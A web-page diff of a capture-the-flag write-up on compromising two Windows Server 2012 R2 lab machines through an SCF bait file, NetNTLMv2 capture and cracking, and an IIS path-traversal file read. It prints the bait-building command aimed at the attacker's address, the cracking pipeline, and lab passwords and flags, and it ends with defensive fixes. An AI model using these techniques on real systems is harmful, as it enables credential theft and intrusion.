@@ -13,20 +13,20 @@
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@400;500;700&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
-<link rel="stylesheet" href="../../assets/style.css">
+<link rel="stylesheet" href="/assets/style.css">
 </head>
 <body>
 <header class="top wrap">
-  <a class="brand" href="../../index.html">lwa7ch<span class="caret">_</span></a>
+  <a class="brand" href="/">lwa7ch<span class="caret">_</span></a>
   <nav class="navr">
-    <a class="navlink" href="../../index.html">writeups</a>
+    <a class="navlink" href="/">writeups</a>
     <a class="navlink" href="https://github.com/vLWa7ch" target="_blank" rel="noopener">github</a>
-    <nav class="langs" aria-label="language"><a class="on" href="index.html" hreflang="en">EN</a><a href="fr.html" hreflang="fr">FR</a><a href="ar.html" hreflang="ar">AR</a></nav>
+    <nav class="langs" aria-label="language"><a class="on" href="/writeups/secdojo-windows-lab/" hreflang="en">EN</a><a href="/writeups/secdojo-windows-lab/fr/" hreflang="fr">FR</a><a href="/writeups/secdojo-windows-lab/ar/" hreflang="ar">AR</a></nav>
   </nav>
 </header>
-
+<div class="progress" id="prog" aria-hidden="true"></div>
 <div class="arthead wrap">
-  <p class="crumb"><a href="../../index.html">lwa7ch_</a> / writeups / secdojo-windows-lab</p>
+  <p class="crumb"><a href="/">lwa7ch_</a> / writeups / secdojo-windows-lab</p>
   <h1 class="title">Two boxes, no domain: from an SCF bait to a blind LFI</h1>
   <p class="subtitle">Windows Server 2012 R2, workgroup, guest-writable share, and an IIS app nobody links to. The winning chain is six small leaks stacked, not one exploit.</p>
   <div class="meta"><span class="b">SecDojo</span><span class="b med">Medium</span><span class="b ok">2/2 flags</span><span>2026-12-02</span><span>·</span><span>~2 h</span><span>·</span><span>14 min</span></div>
@@ -36,43 +36,43 @@
 <div class="wrap">
   <div class="layout">
     <article class="art">
-      <p>The lab hands you two Windows Server 2012 R2 machines over an OpenVPN profile and nothing else. tom at 10.8.0.100, marphaloush at 10.8.0.101. My first mistake was reading &quot;Windows lab&quot; as &quot;Active Directory lab&quot;: I spent the opening minutes hunting for a DC, SPNs, a domain. The port scan had already answered that. No 88, no 389, no 464. Two standalone servers in a workgroup, each with its own local SAM. Once I accepted what the fingerprint was telling me, the lab fell in under two hours.</p><p>This is the full path with the real outputs, rendered exactly as they appeared. The dead ends are in here too, because on this box they carry half the lesson: nearly every classic Windows attack is dead by design, and the chain that works is built out of small leaks chained together.</p>
-      <section id="vpn">
+      <p class="reveal">The lab hands you two Windows Server 2012 R2 machines over an OpenVPN profile and nothing else. tom at 10.8.0.100, marphaloush at 10.8.0.101. My first mistake was reading &quot;Windows lab&quot; as &quot;Active Directory lab&quot;: I spent the opening minutes hunting for a DC, SPNs, a domain. The port scan had already answered that. No 88, no 389, no 464. Two standalone servers in a workgroup, each with its own local SAM. Once I accepted what the fingerprint was telling me, the lab fell in under two hours.</p><p class="reveal">This is the full path with the real outputs, rendered exactly as they appeared. The dead ends are in here too, because on this box they carry half the lesson: nearly every classic Windows attack is dead by design, and the chain that works is built out of small leaks chained together.</p>
+      <section id="vpn" class="reveal">
 <h2><span class="idx">01</span>Get the tunnel up first</h2>
 <p>Boring step, non-negotiable. Everything after it assumes 10.8.0.3 on tun0, and the VPN address changes when the session restarts, which matters later when a bait file hardcodes my address into a UNC path.</p>
 <p>A ping sweep finds the gateway, the two targets and me. Nothing else is alive.</p>
-<figure><img src="../../assets/shots/secdojo/01-vpn.png" alt="Tunnel up, both targets answering. The profile is certificate-based, no user/password." loading="lazy"><figcaption>Tunnel up, both targets answering. The profile is certificate-based, no user/password.</figcaption></figure>
+<figure><img src="/assets/shots/secdojo/01-vpn.png" alt="Tunnel up, both targets answering. The profile is certificate-based, no user/password." loading="lazy"><figcaption>Tunnel up, both targets answering. The profile is certificate-based, no user/password.</figcaption></figure>
 <div class="box note"><div class="bt">Rule I keep re-learning</div><p>Verify the tunnel before touching any tool. An OpenVPN log that never prints &#x27;Initialization Sequence Completed&#x27; means every result after it is a lie you collected carefully.</p></div>
-</section><section id="recon">
+</section><section id="recon" class="reveal">
 <h2><span class="idx">02</span>What the ports say</h2>
 <p>Top-1000 on both boxes. tom speaks SMB, WinRM and RDP. marphaloush adds IIS 8.5 on port 80. Neither exposes 88 or 389, so no KDC, no LDAP, and no ntds.dit to dream about. From here on, everything is local accounts and local secrets.</p>
-<figure><img src="../../assets/shots/secdojo/02-sweep.png" alt="Sweep, then service detection on each target. Two 2012 R2 build 9600, one with a web face." loading="lazy"><figcaption>Sweep, then service detection on each target. Two 2012 R2 build 9600, one with a web face.</figcaption></figure>
-<figure><img src="../../assets/shots/secdojo/03-nmap-tom.png" alt="Sweep, then service detection on each target. Two 2012 R2 build 9600, one with a web face." loading="lazy"><figcaption>Sweep, then service detection on each target. Two 2012 R2 build 9600, one with a web face.</figcaption></figure>
-<figure><img src="../../assets/shots/secdojo/04-nmap-101.png" alt="Sweep, then service detection on each target. Two 2012 R2 build 9600, one with a web face." loading="lazy"><figcaption>Sweep, then service detection on each target. Two 2012 R2 build 9600, one with a web face.</figcaption></figure>
-</section><section id="smb">
+<figure><img src="/assets/shots/secdojo/02-sweep.png" alt="Sweep, then service detection on each target. Two 2012 R2 build 9600, one with a web face." loading="lazy"><figcaption>Sweep, then service detection on each target. Two 2012 R2 build 9600, one with a web face.</figcaption></figure>
+<figure><img src="/assets/shots/secdojo/03-nmap-tom.png" alt="Sweep, then service detection on each target. Two 2012 R2 build 9600, one with a web face." loading="lazy"><figcaption>Sweep, then service detection on each target. Two 2012 R2 build 9600, one with a web face.</figcaption></figure>
+<figure><img src="/assets/shots/secdojo/04-nmap-101.png" alt="Sweep, then service detection on each target. Two 2012 R2 build 9600, one with a web face." loading="lazy"><figcaption>Sweep, then service detection on each target. Two 2012 R2 build 9600, one with a web face.</figcaption></figure>
+</section><section id="smb" class="reveal">
 <h2><span class="idx">03</span>The handshake that decided everything</h2>
 <p>netexec with an empty username is the fastest personality test for a Windows box. tom: null sessions allowed, Guest enabled, signing off, SMBv1 on. marphaloush: anonymous refused outright, Guest disabled.</p>
 <p>That one line of difference is the whole branching of the lab. tom becomes the capture target, because a box that talks to anonymous users can be fed a bait. 101 has to be attacked through its web face or not at all.</p>
-<figure><img src="../../assets/shots/secdojo/05-nxc-fingerprint.png" alt="tom accepts the empty session (Null Auth: True), 101 answers STATUS_ACCESS_DENIED." loading="lazy"><figcaption>tom accepts the empty session (Null Auth: True), 101 answers STATUS_ACCESS_DENIED.</figcaption></figure>
-</section><section id="shares">
+<figure><img src="/assets/shots/secdojo/05-nxc-fingerprint.png" alt="tom accepts the empty session (Null Auth: True), 101 answers STATUS_ACCESS_DENIED." loading="lazy"><figcaption>tom accepts the empty session (Null Auth: True), 101 answers STATUS_ACCESS_DENIED.</figcaption></figure>
+</section><section id="shares" class="reveal">
 <h2><span class="idx">04</span>Guest can write</h2>
 <p>Three custom shares on tom: compta, deepwin, orga, all READ,WRITE for the guest session. The rest is the standard admin and IPC set. When an anonymous session can drop files into a share that a scheduled task crawls as Administrator, the SCF attack is already on the table.</p>
 <p>The share also held a file_backup.zip with a file.scf inside pointing at a dead IP, plus bait files left by a previous session. The zip is effectively the lab showing you the attack it wants. The mechanism only becomes visible with admin access: a task named pocSMB runs every 60 seconds as Administrator, parses every .scf in C:\compta, and reads the IconFile UNC three times in a row. A faithful simulation of a user opening a shared folder.</p>
-<figure><img src="../../assets/shots/secdojo/06-nxc-shares.png" alt="Top: the shares a guest session sees. Bottom: the loot that explains the lab&#x27;s mechanics." loading="lazy"><figcaption>Top: the shares a guest session sees. Bottom: the loot that explains the lab&#x27;s mechanics.</figcaption></figure>
-<figure><img src="../../assets/shots/secdojo/07-smbclient-loot.png" alt="Top: the shares a guest session sees. Bottom: the loot that explains the lab&#x27;s mechanics." loading="lazy"><figcaption>Top: the shares a guest session sees. Bottom: the loot that explains the lab&#x27;s mechanics.</figcaption></figure>
-</section><section id="bait">
+<figure><img src="/assets/shots/secdojo/06-nxc-shares.png" alt="Top: the shares a guest session sees. Bottom: the loot that explains the lab&#x27;s mechanics." loading="lazy"><figcaption>Top: the shares a guest session sees. Bottom: the loot that explains the lab&#x27;s mechanics.</figcaption></figure>
+<figure><img src="/assets/shots/secdojo/07-smbclient-loot.png" alt="Top: the shares a guest session sees. Bottom: the loot that explains the lab&#x27;s mechanics." loading="lazy"><figcaption>Top: the shares a guest session sees. Bottom: the loot that explains the lab&#x27;s mechanics.</figcaption></figure>
+</section><section id="bait" class="reveal">
 <h2><span class="idx">05</span>The bait, byte by byte</h2>
 <p>An SCF file needs exact bytes: CRLF line endings and a UNC path with exactly two backslashes. My first attempt put four backslashes in the file, because printf eats half of what you type. A UNC path with four backslashes is invalid and Windows never authenticates against it, and the failure mode is total silence.</p>
 <pre class="cmd" data-cmd="printf &#x27;[Shell]\r\nCommand=2\r\nIconFile=\\\\10.8.0.3\\share\icon.ico\r\n[Taskbar]\r\nCommand=ToggleDesktop\r\n&#x27; &gt; bait.scf">printf &#x27;[Shell]\r\nCommand=2\r\nIconFile=\\\\10.8.0.3\\share\icon.ico\r\n[Taskbar]\r\nCommand=ToggleDesktop\r\n&#x27; &gt; bait.scf</pre>
-<figure><img src="../../assets/shots/secdojo/08-bait-scf.png" alt="The 0d0a at each line end and the 5c5c before the IP are the whole trick." loading="lazy"><figcaption>The 0d0a at each line end and the 5c5c before the IP are the whole trick.</figcaption></figure>
+<figure><img src="/assets/shots/secdojo/08-bait-scf.png" alt="The 0d0a at each line end and the 5c5c before the IP are the whole trick." loading="lazy"><figcaption>The 0d0a at each line end and the 5c5c before the IP are the whole trick.</figcaption></figure>
 <div class="box warn"><div class="bt">xxd before upload, always</div><p>The cost of skipping the hexdump here was twenty minutes of a perfectly healthy Responder with nothing to catch. The bytes were wrong and nothing complains.</p></div>
-</section><section id="responder">
+</section><section id="responder" class="reveal">
 <h2><span class="idx">06</span>Responder and its two traps</h2>
 <p>Two things bit me. First, -w and -P together kill the process at startup: the WPAD server and the proxy-auth server conflict. Second, stdout redirected to a file stays buffered, so the log reads 0 bytes while the captures pile up in /usr/share/responder/logs/. Trust the session logs, not your redirect.</p>
 <p>Within 90 seconds of the bait landing, the log holds a NetNTLMv2 challenge-response for WIN-8EHFSR9B2UL\Administrator.</p>
-<figure><img src="../../assets/shots/secdojo/09-responder.png" alt="The capture. The hash line is exactly what john --format=netntlmv2 wants." loading="lazy"><figcaption>The capture. The hash line is exactly what john --format=netntlmv2 wants.</figcaption></figure>
+<figure><img src="/assets/shots/secdojo/09-responder.png" alt="The capture. The hash line is exactly what john --format=netntlmv2 wants." loading="lazy"><figcaption>The capture. The hash line is exactly what john --format=netntlmv2 wants.</figcaption></figure>
 <div class="box note"><div class="bt">Why no LLMNR poisoning here</div><p>A tun VPN routes unicast packets only; it does not carry the L2 broadcasts that LLMNR and NBT-NS live on. The only capture path on this lab is a UNC path with your IP hardcoded. If you are waiting for poison on a tun interface, stop waiting.</p></div>
-</section><section id="crack">
+</section><section id="crack" class="reveal">
 <h2><span class="idx">07</span>Strip the junk, then three seconds of john</h2>
 <p>Responder logs are full of ANSI color codes and CR characters. Feed them to john as-is and it prints &#x27;No password hashes loaded&#x27; with no further explanation, which is a genuinely hostile error message. Strip the control characters, extract the hash line, dedupe, then rockyou does the rest.</p>
 <pre class="cmd" data-cmd="sudo cat /usr/share/responder/logs/SMB-NTLMv2-SSP-10.8.0.100.txt \
@@ -86,69 +86,65 @@ john --wordlist=/usr/share/wordlists/rockyou.txt --format=netntlmv2 h.txt">sudo 
   | grep -oP &#x27;Hash\s+:\s+\K.*&#x27; \
   | sort -u &gt; h.txt
 john --wordlist=/usr/share/wordlists/rockyou.txt --format=netntlmv2 h.txt</pre>
-<figure><img src="../../assets/shots/secdojo/10-hash-extract.png" alt="Left: the extraction pipeline. Right: the result." loading="lazy"><figcaption>Left: the extraction pipeline. Right: the result.</figcaption></figure>
-<figure><img src="../../assets/shots/secdojo/11-john.png" alt="Left: the extraction pipeline. Right: the result." loading="lazy"><figcaption>Left: the extraction pipeline. Right: the result.</figcaption></figure>
+<figure><img src="/assets/shots/secdojo/10-hash-extract.png" alt="Left: the extraction pipeline. Right: the result." loading="lazy"><figcaption>Left: the extraction pipeline. Right: the result.</figcaption></figure>
+<figure><img src="/assets/shots/secdojo/11-john.png" alt="Left: the extraction pipeline. Right: the result." loading="lazy"><figcaption>Left: the extraction pipeline. Right: the result.</figcaption></figure>
 <div class="box note"><div class="bt">Three seconds</div><p>P@ssw0rd. Whatever else this lab teaches about chains and oracles, the first domino is a password policy problem. It usually is.</p></div>
-</section><section id="flag1">
+</section><section id="flag1" class="reveal">
 <h2><span class="idx">08</span>WinRM, Pwn3d!, flag 1</h2>
 <p>netexec prints (Pwn3d!) when the account authenticates over WinRM with administrative rights, which also means ADMIN$ and C$ are reachable. One command reads proof.txt off the desktop.</p>
-<figure><img src="../../assets/shots/secdojo/12-winrm-flag1.png" alt="The (Pwn3d!) marker and the first proof." loading="lazy"><figcaption>The (Pwn3d!) marker and the first proof.</figcaption></figure>
+<figure><img src="/assets/shots/secdojo/12-winrm-flag1.png" alt="The (Pwn3d!) marker and the first proof." loading="lazy"><figcaption>The (Pwn3d!) marker and the first proof.</figcaption></figure>
 <div class="flagbox"><div class="lab">FLAG</div><div class="val">flag_5f7f3df4_cd68_4e78_a313_1f26b24e9d29</div></div>
-</section><section id="post">
+</section><section id="post" class="reveal">
 <h2><span class="idx">09</span>What the box hands you after that</h2>
 <p>secretsdump starts RemoteRegistry remotely and pulls the local SAM, the LSA secrets and the DPAPI keys. The SAM holds Administrator (RID 500) and a local account LDAM whose NT hash survives rockyou and rockyou-with-Best64, both of which I ran to be sure. The LSA secrets contain a service password, ROOT#123, that works nowhere else, which I also verified the hard way on 101.</p>
 <p>My favorite artifact of the whole lab: a file named C:\Program, 3.9 KB, sitting in the root of the drive. It is the log of an OpenVPN provisioning crash, a --log &quot;C:\Program Files\...&quot; argument that split on the space. It leaks the VPN server&#x27;s internal IP and the topology. Broken configurations are intelligence.</p>
-<figure><img src="../../assets/shots/secdojo/13-secretsdump.png" alt="SAM, LSA secrets (DefaultPassword: ROOT#123), DPAPI system keys." loading="lazy"><figcaption>SAM, LSA secrets (DefaultPassword: ROOT#123), DPAPI system keys.</figcaption></figure>
-</section><section id="refus">
+<figure><img src="/assets/shots/secdojo/13-secretsdump.png" alt="SAM, LSA secrets (DefaultPassword: ROOT#123), DPAPI system keys." loading="lazy"><figcaption>SAM, LSA secrets (DefaultPassword: ROOT#123), DPAPI system keys.</figcaption></figure>
+</section><section id="refus" class="reveal">
 <h2><span class="idx">10</span>marphaloush: the map of refusals</h2>
 <p>I threw everything tom had given me at the second box and got a clean, informative &#x27;no&#x27; each time. Anonymous: STATUS_ACCESS_DENIED. Guest: STATUS_ACCOUNT_DISABLED. The Administrator password from tom: STATUS_LOGON_FAILURE. Status codes are answers; collect them instead of guessing.</p>
 <p>EternalBlue looked alive on paper, SMBv1 present, signing off, 2012 R2 build, and still died, because the module needs an anonymous SMBv1 session and an IPC$ tree, and 101 refuses both. Metasploit calling the target &#x27;not vulnerable&#x27; in that situation is not a verdict about patch level. It is a statement that the check could not run. A scanner that cannot authenticate has no opinion.</p>
 <p>The NTLM relay from tom to 101 was equally dead, and I confirmed it rather than assumed it: a relay needs the target to hold an account with the same name and the same NT hash. In a workgroup the SAMs are independent, so the Administrator on 101 has a different password, and the machine account WIN-0CHLK1AJTI8$ exists in no local SAM at all. Signing being off changes nothing.</p>
 <p>tom has a second NIC on 176.16.183.142/24, and ARP shows a neighbor at .143, but every connection toward it times out from either box: inter-VM firewall. The VPN is the only road to 101.</p>
-<figure><img src="../../assets/shots/secdojo/14-refus-101.png" alt="Every refusal, with its exact status code. EternalBlue aborts on the anonymous session it needs." loading="lazy"><figcaption>Every refusal, with its exact status code. EternalBlue aborts on the anonymous session it needs.</figcaption></figure>
-</section><section id="shortname">
+<figure><img src="/assets/shots/secdojo/14-refus-101.png" alt="Every refusal, with its exact status code. EternalBlue aborts on the anonymous session it needs." loading="lazy"><figcaption>Every refusal, with its exact status code. EternalBlue aborts on the anonymous session it needs.</figcaption></figure>
+</section><section id="shortname" class="reveal">
 <h2><span class="idx">11</span>The 8.3 oracle</h2>
 <p>The web surface of 101 is almost nothing: one IIS 8.5 site that returns a catch-all 200 for every Host header, and one odd /W3SVC2 folder that 401s. That folder name is an IIS site ID, which is already a leak about how the box was built.</p>
 <p>The IIS ShortName Scanner turns NTFS 8.3 short names into an oracle: OPTIONS requests carrying the magic suffix /~1/.rem answer measurably differently when a matching short name exists, even behind the 401. Two rules on this lab: never go above 5 threads through the VPN, because 20 threads once got my tunnel killed server-side, and trust the scanner&#x27;s method, not manual GETs with *~1*, which the managed pipeline rejects with a 400.</p>
 <pre class="cmd" data-cmd="java -jar iis_shortname_scanner.jar 0 2 &quot;http://10.8.0.101/&quot;   # 0=quiet 2=threads">java -jar iis_shortname_scanner.jar 0 2 &quot;http://10.8.0.101/&quot;   # 0=quiet 2=threads</pre>
-<figure><img src="../../assets/shots/secdojo/15-shortname.png" alt="Vulnerable, and three short names come out: DOWNLO~1.ASP, FILES~1.ASP, WEB~1.CON." loading="lazy"><figcaption>Vulnerable, and three short names come out: DOWNLO~1.ASP, FILES~1.ASP, WEB~1.CON.</figcaption></figure>
+<figure><img src="/assets/shots/secdojo/15-shortname.png" alt="Vulnerable, and three short names come out: DOWNLO~1.ASP, FILES~1.ASP, WEB~1.CON." loading="lazy"><figcaption>Vulnerable, and three short names come out: DOWNLO~1.ASP, FILES~1.ASP, WEB~1.CON.</figcaption></figure>
 <div class="box note"><div class="bt">The .ASP extension is a lie</div><p>8.3 names truncate the extension to three characters. .ASP can be .asp or .aspx. On a 2012 R2 without the classic ASP handler, .asp 404s and .aspx executes. Test the long names both ways before concluding anything.</p></div>
-</section><section id="lfi">
+</section><section id="lfi" class="reveal">
 <h2><span class="idx">12</span>Marpha reads any file you name</h2>
 <p>files.aspx and download.aspx belong to a small app titled Marpha. WebForms, so every POST carries __VIEWSTATE, __VIEWSTATEGENERATOR and __EVENTVALIDATION, scraped fresh from the GET each time. The input field is a filename, and the backend passes it to File.ReadAllLines without a filter in sight.</p>
 <p>The error messages are the map. &#x27;..\web.config&#x27; answers &quot;Could not find file &#x27;c:\windows\system32\web.config&#x27;&quot;, which tells you the process cwd is system32 and that traversal is not blocked in any way. Relative paths climb, absolute paths work, and the Desktop proof.txt is one POST away.</p>
 <pre class="cmd" data-cmd="python3 read.py download.aspx &#x27;C:\Users\Administrator\Desktop\proof.txt&#x27;">python3 read.py download.aspx &#x27;C:\Users\Administrator\Desktop\proof.txt&#x27;</pre>
-<figure><img src="../../assets/shots/secdojo/16-aspx-discovery.png" alt="Left: the .aspx long names answer 200 where .asp 404s. Right: the second proof, printed after &lt;/html&gt;." loading="lazy"><figcaption>Left: the .aspx long names answer 200 where .asp 404s. Right: the second proof, printed after &lt;/html&gt;.</figcaption></figure>
-<figure><img src="../../assets/shots/secdojo/17-lfi-flag2.png" alt="Left: the .aspx long names answer 200 where .asp 404s. Right: the second proof, printed after &lt;/html&gt;." loading="lazy"><figcaption>Left: the .aspx long names answer 200 where .asp 404s. Right: the second proof, printed after &lt;/html&gt;.</figcaption></figure>
+<figure><img src="/assets/shots/secdojo/16-aspx-discovery.png" alt="Left: the .aspx long names answer 200 where .asp 404s. Right: the second proof, printed after &lt;/html&gt;." loading="lazy"><figcaption>Left: the .aspx long names answer 200 where .asp 404s. Right: the second proof, printed after &lt;/html&gt;.</figcaption></figure>
+<figure><img src="/assets/shots/secdojo/17-lfi-flag2.png" alt="Left: the .aspx long names answer 200 where .asp 404s. Right: the second proof, printed after &lt;/html&gt;." loading="lazy"><figcaption>Left: the .aspx long names answer 200 where .asp 404s. Right: the second proof, printed after &lt;/html&gt;.</figcaption></figure>
 <div class="flagbox"><div class="lab">FLAG</div><div class="val">flag_019127a3_3926_4894_bfbb_ac36f494ff5b</div></div>
 <div class="box warn"><div class="bt">The flag is not in the form</div><p>The file content is written by a final Response.Write, after the closing &lt;/html&gt; tag, not inside the form block. If you parse only the form you will decide the app is broken and move on. I nearly did.</p></div>
-</section><section id="deadends">
+</section><section id="deadends" class="reveal">
 <h2><span class="idx">13</span>Dead ends, priced</h2>
 <p>Each row is a refusal with a reason. A dead end without a reason is just wasted time you are about to waste again.</p>
 <table><thead><tr><th>x</th><th>result</th><th>why</th></tr></thead><tbody><tr><td>Password reuse tom to 101</td><td>STATUS_LOGON_FAILURE</td><td>workgroup SAMs are independent</td></tr><tr><td>Spray 7 users x 16 passwords</td><td>0 hits</td><td>lockout off, but strong local passwords on 101</td></tr><tr><td>EternalBlue</td><td>aborted</td><td>anonymous SMB session and IPC$ both refused</td></tr><tr><td>nmap smb-vuln-ms17-010</td><td>silent</td><td>the check also needs a session</td></tr><tr><td>PetitPotam / PrinterBug coercion</td><td>not attempted</td><td>captures the machine account: not crackable, not relatable in workgroup</td></tr><tr><td>LLMNR / NBT-NS poisoning</td><td>no traffic</td><td>tun carries unicast only</td></tr><tr><td>Host headers / vhosts</td><td>catch-all 200</td><td>one real site on :80</td></tr><tr><td>GET on short names / web.config</td><td>404</td><td>requestFiltering and the static handler block 8.3 in GET</td></tr><tr><td>Crack the LDAM NT hash</td><td>0 hits</td><td>rockyou and Best64 insufficient, generated password</td></tr></tbody></table>
-</section><section id="defense">
+</section><section id="defense" class="reveal">
 <h2><span class="idx">14</span>If I were the defender</h2>
 <p>Every link in the chain has a boring fix, and none of them involve buying anything:</p>
 <ul class="def"><li>Disable the Guest account and null sessions; take Everyone-write off every share.</li><li>Require SMB signing everywhere; block outbound 445/139 from workstations so UNC baits have nowhere to go.</li><li>Audit scheduled tasks that crawl shares with privileged accounts.</li><li>fsutil 8dot3name set 1 and purge existing short names; block the ~ sequence in requestFiltering.</li><li>customErrors On: the &#x27;Could not find file&#x27; messages drew the entire attack map.</li><li>Whitelist file reads server-side; never pass a user path to File.ReadAllLines.</li><li>Retire 2012 R2 and SMBv1.</li></ul>
-</section><section id="resources">
-<h2><span class="idx">15</span>Resources</h2>
-<p>I also built a 17-page instructor course out of this hunt (in French): every concept from SAM to 8.3 names, every tool with its syntax and the exact traps that bit, the full command-by-command walkthrough, the dead ends and the defensive view. It is linked here as a PDF.</p>
-<a class="pdf" href="../../assets/cours_ad_lab.pdf" target="_blank" rel="noopener">⬇ 17-page instructor course (PDF, in French)</a>
 </section>
       <nav class="next">
-        <a href="../htb-handler/index.html">← Handler: an insane AD lab that switches off the whole playbook</a>
-        <a href="../../index.html">↑ writeups</a>
+        <a href="/writeups/htb-handler/">← Handler: an insane AD lab that switches off the whole playbook</a>
+        <a href="/">↑ writeups</a>
       </nav>
     </article>
     <aside class="toc">
       <div class="toch">toc</div>
-      <a href="#vpn"><span class="n">01</span>Get the tunnel up first</a><a href="#recon"><span class="n">02</span>What the ports say</a><a href="#smb"><span class="n">03</span>The handshake that decided everything</a><a href="#shares"><span class="n">04</span>Guest can write</a><a href="#bait"><span class="n">05</span>The bait, byte by byte</a><a href="#responder"><span class="n">06</span>Responder and its two traps</a><a href="#crack"><span class="n">07</span>Strip the junk, then three seconds of john</a><a href="#flag1"><span class="n">08</span>WinRM, Pwn3d!, flag 1</a><a href="#post"><span class="n">09</span>What the box hands you after that</a><a href="#refus"><span class="n">10</span>marphaloush: the map of refusals</a><a href="#shortname"><span class="n">11</span>The 8.3 oracle</a><a href="#lfi"><span class="n">12</span>Marpha reads any file you name</a><a href="#deadends"><span class="n">13</span>Dead ends, priced</a><a href="#defense"><span class="n">14</span>If I were the defender</a><a href="#resources"><span class="n">15</span>Resources</a>
+      <a href="#vpn"><span class="n">01</span>Get the tunnel up first</a><a href="#recon"><span class="n">02</span>What the ports say</a><a href="#smb"><span class="n">03</span>The handshake that decided everything</a><a href="#shares"><span class="n">04</span>Guest can write</a><a href="#bait"><span class="n">05</span>The bait, byte by byte</a><a href="#responder"><span class="n">06</span>Responder and its two traps</a><a href="#crack"><span class="n">07</span>Strip the junk, then three seconds of john</a><a href="#flag1"><span class="n">08</span>WinRM, Pwn3d!, flag 1</a><a href="#post"><span class="n">09</span>What the box hands you after that</a><a href="#refus"><span class="n">10</span>marphaloush: the map of refusals</a><a href="#shortname"><span class="n">11</span>The 8.3 oracle</a><a href="#lfi"><span class="n">12</span>Marpha reads any file you name</a><a href="#deadends"><span class="n">13</span>Dead ends, priced</a><a href="#defense"><span class="n">14</span>If I were the defender</a>
     </aside>
   </div>
 </div>
 <footer class="foot wrap">
-  <span>© 2026 lwa7ch — Terminal captures rendered with pyclishot. Site hand-built, no framework.</span>
-  <span>Heads up: these writeups contain full solutions, flags and lab credentials. All targets are legal CTF lab platforms.</span>
+  <span>© 2026 Hamza El Mourabit — lwa7ch</span>
+  <a href="https://github.com/vLWa7ch" target="_blank" rel="noopener">github.com/vLWa7ch</a>
 </footer>
 <script>
 document.querySelectorAll('pre.cmd').forEach(function(pre){
@@ -159,6 +155,73 @@ document.querySelectorAll('pre.cmd').forEach(function(pre){
   });
   pre.appendChild(b);
 });
+document.documentElement.classList.add('jfx');
+(function(){ // reading progress
+  var p = document.getElementById('prog');
+  if (!p) return;
+  var upd = function(){
+    var h = document.documentElement;
+    var max = h.scrollHeight - h.clientHeight;
+    var v = max > 0 ? (h.scrollTop || document.body.scrollTop) / max : 0;
+    p.style.width = (v * 100).toFixed(2) + '%';
+  };
+  addEventListener('scroll', upd, {passive: true});
+  addEventListener('resize', upd);
+  upd();
+})();
+(function(){ // scroll reveals
+  var els = document.querySelectorAll('.reveal');
+  if (!els.length) return;
+  var rm = matchMedia('(prefers-reduced-motion: reduce)').matches;
+  if (rm || !('IntersectionObserver' in window)) return;
+  var io = new IntersectionObserver(function(entries){
+    entries.forEach(function(en){
+      if (en.isIntersecting) { en.target.classList.add('in'); io.unobserve(en.target); }
+    });
+  }, {rootMargin: '0px 0px -6% 0px', threshold: 0.04});
+  els.forEach(function(el){ el.classList.add('pre'); io.observe(el); });
+  setTimeout(function(){ els.forEach(function(el){ el.classList.remove('pre'); }); }, 5000); // safety net
+})();
+(function(){ // terminal typing, line by line
+  var t = document.getElementById('term');
+  if (!t) return;
+  var rm = matchMedia('(prefers-reduced-motion: reduce)').matches;
+  var lines = t.querySelectorAll('.ln');
+  if (rm || !lines.length) return;
+  var i = 0;
+  var tick = function(){
+    if (i >= lines.length) return;
+    lines[i].classList.add('typed');
+    var isCmd = !!lines[i].querySelector('.p') && lines[i].querySelector('.p').textContent.trim() !== '';
+    i++;
+    setTimeout(tick, isCmd ? 420 : 130);
+  };
+  setTimeout(tick, 300);
+})();
+(function(){ // toc scrollspy
+  var toc = document.querySelector('.toc');
+  if (!toc || !('IntersectionObserver' in window)) return;
+  var links = {};
+  toc.querySelectorAll('a').forEach(function(a){ links[a.getAttribute('href').slice(1)] = a; });
+  var secs = document.querySelectorAll('article.art section[id]');
+  if (!secs.length) return;
+  var io = new IntersectionObserver(function(entries){
+    entries.forEach(function(en){
+      if (en.isIntersecting && links[en.target.id]) {
+        toc.querySelectorAll('a.cur').forEach(function(x){ x.classList.remove('cur'); });
+        links[en.target.id].classList.add('cur');
+      }
+    });
+  }, {rootMargin: '-12% 0px -72% 0px'});
+  secs.forEach(function(s){ io.observe(s); });
+})();
+(function(){ // figure fade-in on load
+  document.querySelectorAll('figure img').forEach(function(im){
+    if (im.complete && im.naturalWidth > 0) { im.classList.add('ld'); return; }
+    im.addEventListener('load', function(){ im.classList.add('ld'); });
+    im.addEventListener('error', function(){ im.classList.add('ld'); });
+  });
+})();
 </script>
 </body>
 </html>
